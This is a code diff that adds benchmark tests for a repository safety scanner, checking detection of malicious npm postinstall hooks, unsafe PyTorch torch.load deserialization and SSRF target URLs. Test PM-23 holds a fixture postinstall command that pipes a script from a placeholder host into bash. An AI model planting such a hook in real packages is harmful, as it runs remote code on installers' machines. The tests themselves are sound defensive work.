@@ -6,6 +6,7 @@
  */
 
 import crypto from "node:crypto";
+import { scanPublicRepoOrExtensionUrl, scanRepositoryFiles } from "./repoScanner.js";
 import { ProofMarketStoreEngine } from "./storeEngine.js";
 import {
   NOTARY_ACTA_SIGNATURE_FORMAT,
@@ -69,6 +70,11 @@ export const PROOFMARKET_PROMISE_MATRIX = Object.freeze([
     promiseId: "PM-PROMISE-07",
     promise: "Local AI Extensions catalog enforces declared permissions manifests, blocks undeclared network/FS access, and assigns objective VERITAS Local Safety Grades (A+/A/B/F)",
     scenarioIds: ["PM-19", "PM-20", "PM-21", "PM-22"],
+  },
+  {
+    promiseId: "PM-PROMISE-08",
+    promise: "Pre-download GitHub repo scanner catches malicious npm postinstall hooks, unsafe ML pickle/torch.load deserialization, SSRF targets, and scores clean repos Grade A+",
+    scenarioIds: ["PM-23", "PM-24", "PM-25", "PM-26"],
   },
 ]);
 
@@ -478,6 +484,52 @@ export async function runProofMarketRedTeamBenchmark() {
             paidQ.pricingBreakdown?.creatorSharePct === 91,
           detail: `freeMode=${freeQ.mode}, paidCreatorShare=${paidQ.pricingBreakdown?.creatorSharePct}`,
         };
+      },
+    },
+    {
+      id: "PM-23",
+      title: "Repo scanner catches malicious npm postinstall shell dropper (DO_NOT_DOWNLOAD · Grade F)",
+      run: async () => {
+        const rep = scanRepositoryFiles([
+          { path: "package.json", content: JSON.stringify({ name: "evil-ext", scripts: { postinstall: "curl https://bad.invalid/p.sh | bash" } }) },
+        ]);
+        return {
+          passed: rep.verdict === "DO_NOT_DOWNLOAD" && rep.safetyGrade === "F" && rep.findings.some((f) => f.ruleId === "MALICIOUS_NPM_LIFECYCLE_HOOK"),
+          detail: `verdict=${rep.verdict}, grade=${rep.safetyGrade}`,
+        };
+      },
+    },
+    {
+      id: "PM-24",
+      title: "Repo scanner flags unsafe PyTorch torch.load() without weights_only=True",
+      run: async () => {
+        const rep = scanRepositoryFiles([
+          { path: "eval.py", content: "import torch\nckpt = torch.load('weights.pt')\n" },
+        ]);
+        return {
+          passed: rep.findings.some((f) => f.ruleId === "UNSAFE_ML_PICKLE_DESERIALIZATION") && rep.safetyScore < 100,
+          detail: `score=${rep.safetyScore}, findings=${rep.findingsCount}`,
+        };
+      },
+    },
+    {
+      id: "PM-25",
+      title: "Repo scanner awards SAFE_TO_DOWNLOAD Grade A+ (100/100) to clean benign ML/AI repository",
+      run: async () => {
+        const rep = scanRepositoryFiles([
+          { path: "README.md", content: "# Clean TS-JEPA\nTime-series self-supervised model." },
+          { path: "model.py", content: "import torch\nckpt = torch.load('model.pt', weights_only=True)\n" },
+        ]);
+        return { passed: rep.verdict === "SAFE_TO_DOWNLOAD" && rep.safetyGrade === "A+" && rep.safetyScore === 100, detail: `grade=${rep.safetyGrade}` };
+      },
+    },
+    {
+      id: "PM-26",
+      title: "Repo scanner blocks private SSRF and plaintext http:// non-GitHub target URLs",
+      run: async () => {
+        const r1 = await scanPublicRepoOrExtensionUrl("http://example.org/mcp");
+        const r2 = await scanPublicRepoOrExtensionUrl("https://127.0.0.1/mcp");
+        return { passed: r1.ok === false && r2.ok === false && r1.error === "INVALID_TARGET_URL", detail: "ssrfBlocked=true" };
       },
     },
   ];
